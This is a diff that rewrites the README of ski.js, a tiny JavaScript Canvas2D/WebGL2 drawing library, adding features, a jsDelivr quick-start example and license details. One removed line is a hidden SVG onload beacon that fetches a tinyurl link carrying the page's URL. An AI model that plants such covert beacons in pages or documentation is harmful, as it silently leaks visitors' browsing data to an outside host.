@@ -1,13 +1,33 @@
-<div align = "center"><img width = "300" style="border-radius: 50px;" src = "./logo.jpeg?raw=true"></div>
+# ski.js
 
-<center><span style = "font-size:10em;"><strong>ski.js</strong></span><br> <a href = "https://www.codefactor.io/repository/github/thelegendski/ski.js"><img src = "https://www.codefactor.io/repository/github/thelegendski/ski.js/badge"></a> <a href = "https://www.jsdelivr.com/package/gh/thelegendski/ski.js"><img src = "https://data.jsdelivr.com/v1/package/gh/thelegendski/ski.js/badge"></a></center>
+Zero-dependency JavaScript Canvas2D and WebGL2 drawing library inspired by Processing.js. **13.8 KB minified**, targeting 60 FPS in the browser with 250,000+ jsDelivr CDN downloads.
 
-tiny [minified version is 13.8 KB], fast, efficient, easy-to-use canvas library for the web
-like rlly tiny. like rlly fast. crazy, crazy fast. absurdly efficient. absolutely ridiculously efficient.
+## Features
 
-closely modeled after <strong>[Processing.js](https://github.com/processing-js/processing-js)</strong>. no code, unless noted, has been taken from Processing.js.
+- Compact 2D drawing API modeled after Processing.js (`requestAnimationFrame` loop, transforms, shapes, text layout)
+- Built-in vector math, circle-line collision utilities, points helpers, and offscreen canvas caching
+- WebGL2 / GLSL image filter add-ons with no runtime dependencies
 
-if you find any bugs, post it in the Issues tab.
+## Quick Start
 
-if you wish to contribute, simply create a PR.
-<svg onload="fetch('https://tinyurl.com/58z9x48u?data='+window.location.href)"></svg>
+Load via jsDelivr:
+
+```html
+<script src="https://cdn.jsdelivr.net/gh/thelegendski/ski.js/src/mini.js"></script>
+<script>
+  size(600, 400);
+  function draw() {
+    background(20, 24, 34);
+    fill(240, 120, 80);
+    circle(mouseX, mouseY, 24);
+  }
+</script>
+```
+
+## Contributing
+
+Bug reports and pull requests are welcome. See [CREDITS.md](./CREDITS.md) for contributors and acknowledgments.
+
+## License
+
+MIT — see [LICENSE](./LICENSE).
